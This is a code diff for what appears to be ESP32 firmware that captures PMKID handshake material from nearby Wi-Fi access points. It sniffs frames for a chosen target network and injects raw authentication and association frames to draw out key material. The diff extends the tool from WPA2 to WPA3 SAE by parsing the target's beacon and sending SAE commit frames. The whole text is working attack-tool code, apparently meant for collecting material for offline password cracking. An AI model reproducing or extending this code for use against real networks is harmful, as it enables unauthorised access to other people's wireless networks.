@@ -6,17 +6,7 @@
 static QueueHandle_t queue_ = nullptr;
 static uint8_t targetBssid_[6];
 static bool    capturing_ = false;
-
-// Standard WPA2-Personal (CCMP pairwise, PSK AKM) RSN information element. Covers the overwhelming
-// majority of home/office WPA2 networks; it will not work against TKIP-only or WPA3-SAE networks.
-static const uint8_t RSN_IE[] = {
-    0x30, 0x14,                          // tag 48 (RSN), length 20
-    0x01, 0x00,                          // version 1
-    0x00, 0x0F, 0xAC, 0x04,              // group cipher: CCMP
-    0x01, 0x00, 0x00, 0x0F, 0xAC, 0x04,  // pairwise cipher count=1: CCMP
-    0x01, 0x00, 0x00, 0x0F, 0xAC, 0x02,  // AKM count=1: PSK
-    0x00, 0x00,                          // RSN capabilities
-};
+static PmkApSecurity targetSec_{};
 
 static void IRAM_ATTR onPacket(void *buf, wifi_promiscuous_pkt_type_t type)
 {
@@ -36,11 +26,25 @@ static void IRAM_ATTR onPacket(void *buf, wifi_promiscuous_pkt_type_t type)
 
     if (type11 == 0 && (subtype == 8 || subtype == 5)) {   // beacon or probe response
         ev.isBeacon = true;
+        ev.isSae = false;
         uint32_t n = len > sizeof(ev.raw) ? sizeof(ev.raw) : len;
         memcpy(ev.raw, p, n);
         ev.len = n;
         xQueueSendFromISR(queue_, &ev, nullptr);
         return;
+    }
+
+    if (type11 == 0 && subtype == 11) {   // Authentication frame (WPA3 SAE commit / confirm)
+        uint16_t trans = 0, status = 0;
+        if (pmkIsSaeAuth(p, len, trans, status)) {
+            ev.isBeacon = false;
+            ev.isSae = true;
+            uint32_t n = len > sizeof(ev.raw) ? sizeof(ev.raw) : len;
+            memcpy(ev.raw, p, n);
+            ev.len = n;
+            xQueueSendFromISR(queue_, &ev, nullptr);
+            return;
+        }
     }
 
     if (type11 != 2) return;   // only care about data frames beyond this point
@@ -53,6 +57,7 @@ static void IRAM_ATTR onPacket(void *buf, wifi_promiscuous_pkt_type_t type)
     if (llc[0] != 0xAA || llc[1] != 0xAA || llc[2] != 0x03 || llc[6] != 0x88 || llc[7] != 0x8E) return;
 
     ev.isBeacon = false;
+    ev.isSae = false;
     uint32_t n = len > sizeof(ev.raw) ? sizeof(ev.raw) : len;
     memcpy(ev.raw, p, n);
     ev.len = n;
@@ -68,6 +73,7 @@ bool pmkStartCapture(const uint8_t bssid[6], int channel)
 {
     if (!queue_) return false;
     memcpy(targetBssid_, bssid, 6);
+    memset(&targetSec_, 0, sizeof(targetSec_));
     xQueueReset(queue_);
     esp_wifi_set_promiscuous(false);
     wifi_promiscuous_filter_t filter = {WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA};
@@ -110,11 +116,24 @@ void pmkSendAuth(const uint8_t bssid[6], int channel)
     esp_wifi_80211_tx(WIFI_IF_STA, f, n, true);
 }
 
-void pmkSendAssoc(const uint8_t bssid[6], int channel, const char *ssid)
+void pmkSendSaeCommit(const uint8_t bssid[6], int channel)
+{
+    esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    uint8_t f[256];
+    int n = buildHeader(f, 0x00B0, bssid);   // type=mgmt, subtype=auth
+    n += pmkBuildSaeCommitBody(f + n, 19);
+    esp_wifi_80211_tx(WIFI_IF_STA, f, n, true);
+}
+
+void pmkSendAssoc(const uint8_t bssid[6], int channel, const char *ssid, int retry)
 {
     esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
     static const uint8_t RATES[] = {0x82, 0x84, 0x8B, 0x96, 0x0C, 0x12, 0x18, 0x24};
-    uint8_t f[24 + 2 + 2 + 2 + 32 + 2 + sizeof(RATES) + sizeof(RSN_IE)];
+
+    uint8_t secIe[32];
+    int secIeLen = pmkBuildSecurityIe(targetSec_, retry, secIe);
+
+    uint8_t f[256];
     int n = buildHeader(f, 0x0000, bssid);   // type=mgmt, subtype=assoc request
 
     f[n++] = 0x11; f[n++] = 0x00;            // capability info: ESS + Privacy
@@ -127,7 +146,7 @@ void pmkSendAssoc(const uint8_t bssid[6], int channel, const char *ssid)
     f[n++] = 0x01; f[n++] = sizeof(RATES);       // supported rates element
     memcpy(f + n, RATES, sizeof(RATES)); n += sizeof(RATES);
 
-    memcpy(f + n, RSN_IE, sizeof(RSN_IE)); n += sizeof(RSN_IE);
+    memcpy(f + n, secIe, secIeLen); n += secIeLen;
 
     esp_wifi_80211_tx(WIFI_IF_STA, f, n, true);
 }
@@ -135,5 +154,14 @@ void pmkSendAssoc(const uint8_t bssid[6], int channel, const char *ssid)
 bool pmkPoll(PmkCapEvent &ev)
 {
     if (!queue_) return false;
-    return xQueueReceive(queue_, &ev, 0) == pdTRUE;
+    bool ok = (xQueueReceive(queue_, &ev, 0) == pdTRUE);
+    if (ok && ev.isBeacon) {
+        pmkParseBeacon(ev.raw, ev.len, targetSec_);
+    }
+    return ok;
+}
+
+const PmkApSecurity &pmkTargetSecurity()
+{
+    return targetSec_;
 }
